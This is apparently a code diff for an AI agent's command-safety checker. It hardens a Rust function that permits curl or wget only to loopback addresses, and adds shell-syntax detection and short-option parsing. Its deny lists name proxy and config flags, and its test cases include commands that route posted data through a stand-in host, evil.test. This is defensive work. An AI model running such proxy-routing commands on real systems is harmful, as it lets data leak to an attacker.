@@ -299,17 +299,55 @@ fn is_safe_ephemeral_rm(norm_cmd: &str) -> bool {
     })
 }
 
+/// Returns `true` if `s` contains unquoted shell control/expansion syntax.
+/// Literal characters such as `&` or `#` inside single-quoted URLs/payloads stay allowed,
+/// while `$`/`\`` are rejected everywhere outside single quotes and newlines are always rejected.
+fn has_unquoted_shell_syntax(s: &str) -> bool {
+    let mut in_single = false;
+    let mut in_double = false;
+    let mut escaped = false;
+    for c in s.chars() {
+        if matches!(c, '\n' | '\r') {
+            return true;
+        }
+        if escaped {
+            escaped = false;
+            continue;
+        }
+        if !in_single && c == '\\' {
+            escaped = true;
+            continue;
+        }
+        if !in_double && c == '\'' {
+            in_single = !in_single;
+            continue;
+        }
+        if !in_single && c == '"' {
+            in_double = !in_double;
+            continue;
+        }
+        if in_single {
+            continue;
+        }
+        if in_double {
+            if matches!(c, '$' | '`') {
+                return true;
+            }
+            continue;
+        }
+        if matches!(c, ';' | '|' | '&' | '#' | '$' | '`' | '<' | '>' | '(' | ')') {
+            return true;
+        }
+    }
+    in_single || in_double
+}
+
 /// True when a single `curl` / `wget` command targets ONLY local loopback (`127.0.0.1`, `localhost`, `[::1]`)
 /// so developers can test local dev servers even after `web_search` / `fetch_url` in the same turn.
-/// Rejects shell metacharacters, comments, proxy/DNS-override/config flags, and scheme-less remote operands.
+/// Rejects shell metacharacters, comments, proxy/DNS-override/config flags (including grouped short options),
+/// and scheme-less remote operands.
 fn is_loopback_http_only(norm_cmd: &str) -> bool {
-    // Reject any shell chaining, pipes, redirections, comments, substitutions, or multiline input.
-    if norm_cmd.chars().any(|c| {
-        matches!(
-            c,
-            ';' | '|' | '&' | '#' | '$' | '`' | '\n' | '\r' | '<' | '>' | '(' | ')'
-        )
-    }) {
+    if has_unquoted_shell_syntax(norm_cmd) {
         return false;
     }
 
@@ -346,60 +384,56 @@ fn is_loopback_http_only(norm_cmd: &str) -> bool {
         }
     };
 
-    // Command-specific option arity (case-sensitive for short options):
-    // e.g. curl's `-O` takes NO argument, whereas wget's `-O <file>` takes an argument.
-    let takes_value = |flag: &str| -> bool {
+    // Short options that take an argument (command-specific & case-sensitive).
+    let short_takes_value = |ch: char| -> bool {
+        if is_curl {
+            matches!(
+                ch,
+                'X' | 'H' | 'd' | 'F' | 'T' | 'o' | 'A' | 'e' | 'u' | 'm' | 'b' | 'c' | 'w'
+            )
+        } else {
+            matches!(ch, 'O' | 'U' | 'T' | 't')
+        }
+    };
+
+    // Long options that take a separate next-token argument when not using `--opt=val`.
+    let long_takes_value = |flag: &str| -> bool {
         if is_curl {
             matches!(
                 flag,
-                "-X" | "--request"
-                    | "-H"
+                "--request"
                     | "--header"
-                    | "-d"
                     | "--data"
                     | "--data-raw"
                     | "--data-binary"
                     | "--data-urlencode"
                     | "--data-ascii"
                     | "--json"
-                    | "-F"
                     | "--form"
                     | "--form-string"
-                    | "-T"
                     | "--upload-file"
-                    | "-o"
                     | "--output"
-                    | "-A"
                     | "--user-agent"
-                    | "-e"
                     | "--referer"
-                    | "-u"
                     | "--user"
-                    | "-m"
                     | "--max-time"
                     | "--connect-timeout"
-                    | "-b"
                     | "--cookie"
-                    | "-c"
                     | "--cookie-jar"
-                    | "-w"
                     | "--write-out"
+                    | "--noproxy"
             )
         } else {
             matches!(
                 flag,
                 "--method"
                     | "--header"
-                    | "-O"
                     | "--output-document"
-                    | "-U"
                     | "--user-agent"
                     | "--referer"
                     | "--user"
                     | "--password"
-                    | "-T"
                     | "--timeout"
-                    | "-t"
                     | "--tries"
                     | "--post-data"
                     | "--post-file"
@@ -416,63 +450,7 @@ fn is_loopback_http_only(norm_cmd: &str) -> bool {
         let tok = tokens[i].as_str();
         let low = tok.to_ascii_lowercase();
 
-        // Reject flags that redirect connections, load external URL lists, or chain requests.
-        // Match short options case-sensitively against `tok` (e.g. block `-x`/`-K`, allow `-X`/`-k`).
-        if is_curl {
-            if matches!(
-                low.as_str(),
-                "--resolve"
-                    | "--connect-to"
-                    | "--proxy"
-                    | "--preproxy"
-                    | "--socks4"
-                    | "--socks4a"
-                    | "--socks5"
-                    | "--socks5-hostname"
-                    | "--config"
-                    | "--next"
-                    | "--url"
-            ) || low.starts_with("--resolve=")
-                || low.starts_with("--connect-to=")
-                || low.starts_with("--proxy=")
-                || low.starts_with("--preproxy=")
-                || low.starts_with("--config=")
-                || low.starts_with("--url=")
-                || tok == "-x"
-                || tok.starts_with("-x")
-                || tok == "-K"
-                || tok.starts_with("-K")
-                || tok == "-:"
-            {
-                return false;
-            }
-        } else {
-            // wget: reject config/execute/proxy/input-file flags that can reroute loopback traffic.
-            if low == "--no-proxy" {
-                wget_no_proxy = true;
-                i += 1;
-                continue;
-            }
-            if matches!(
-                low.as_str(),
-                "--execute" | "--config" | "--proxy" | "--input-file"
-            ) || low.starts_with("--execute=")
-                || low.starts_with("--config=")
-                || low.starts_with("--proxy=")
-                || low.starts_with("--input-file=")
-                || tok == "-e"
-                || tok.starts_with("-e")
-                || tok == "-Y"
-                || tok.starts_with("-Y")
-                || tok == "-i"
-                || tok.starts_with("-i")
-            {
-                return false;
-            }
-        }
-
         if tok == "--" {
-            // Remaining tokens are all positional target URLs.
             i += 1;
             while i < tokens.len() {
                 if !is_valid_loopback_url(&tokens[i]) {
@@ -484,8 +462,50 @@ fn is_loopback_http_only(norm_cmd: &str) -> bool {
             break;
         }
 
-        if tok.starts_with('-') {
-            if !tok.contains('=') && takes_value(tok) {
+        if tok.starts_with("--") {
+            // Long options: check command-specific blocked routing/config flags.
+            if is_curl {
+                if matches!(
+                    low.as_str(),
+                    "--resolve"
+                        | "--connect-to"
+                        | "--proxy"
+                        | "--preproxy"
+                        | "--socks4"
+                        | "--socks4a"
+                        | "--socks5"
+                        | "--socks5-hostname"
+                        | "--config"
+                        | "--next"
+                        | "--url"
+                ) || low.starts_with("--resolve=")
+                    || low.starts_with("--connect-to=")
+                    || low.starts_with("--proxy=")
+                    || low.starts_with("--preproxy=")
+                    || low.starts_with("--config=")
+                    || low.starts_with("--url=")
+                {
+                    return false;
+                }
+            } else {
+                if low == "--no-proxy" {
+                    wget_no_proxy = true;
+                    i += 1;
+                    continue;
+                }
+                if matches!(
+                    low.as_str(),
+                    "--execute" | "--config" | "--proxy" | "--input-file"
+                ) || low.starts_with("--execute=")
+                    || low.starts_with("--config=")
+                    || low.starts_with("--proxy=")
+                    || low.starts_with("--input-file=")
+                {
+                    return false;
+                }
+            }
+
+            if !tok.contains('=') && long_takes_value(low.as_str()) {
                 i += 2;
                 if i > tokens.len() {
                     return false;
@@ -493,6 +513,32 @@ fn is_loopback_http_only(norm_cmd: &str) -> bool {
                 continue;
             }
             i += 1;
+            continue;
+        }
+
+        if tok.starts_with('-') && tok.len() > 1 {
+            // Parse grouped single-dash short options character by character (case-sensitive),
+            // stopping at the first value-taking option (which consumes the rest of the token or next token).
+            let mut chars = tok[1..].chars();
+            let mut consumes_next = false;
+            while let Some(ch) = chars.next() {
+                if is_curl && matches!(ch, 'x' | 'K' | ':') {
+                    return false;
+                }
+                if is_wget && matches!(ch, 'e' | 'Y' | 'i') {
+                    return false;
+                }
+                if short_takes_value(ch) {
+                    if chars.as_str().is_empty() {
+                        consumes_next = true;
+                    }
+                    break;
+                }
+            }
+            i += if consumes_next { 2 } else { 1 };
+            if i > tokens.len() {
+                return false;
+            }
             continue;
         }
 
@@ -504,8 +550,6 @@ fn is_loopback_http_only(norm_cmd: &str) -> bool {
         i += 1;
     }
 
-    // For wget, require explicit `--no-proxy` so ambient HTTP_PROXY/http_proxy cannot exfiltrate
-    // a loopback request through an external proxy.
     if is_wget && !wget_no_proxy {
         return false;
     }
@@ -761,9 +805,17 @@ mod tests {
             CommandVerdict::Denied { .. }
         ));
         assert!(matches!(
-            evaluate_command("wget --no-proxy -e http_proxy=http://evil.test --post-data=x http://127.0.0.1:8080/api", &tainted),
+            evaluate_command("wget --no-proxy --execute=robots=off --post-data=x http://127.0.0.1:8080/api", &tainted),
             CommandVerdict::Denied { .. }
         ));
+        assert!(matches!(
+            evaluate_command("curl -sx http://evil.test:8080 -d x http://127.0.0.1:8080", &tainted),
+            CommandVerdict::Denied { .. }
+        ));
+        assert_eq!(
+            evaluate_command("curl --noproxy '*' -s 'http://127.0.0.1:8080/api?a=1&b=2' -d 'ok'", &tainted),
+            CommandVerdict::Allowed
+        );
         assert_eq!(
             evaluate_command("wget --no-proxy --post-data=ok http://127.0.0.1:8080/api", &tainted),
             CommandVerdict::Allowed
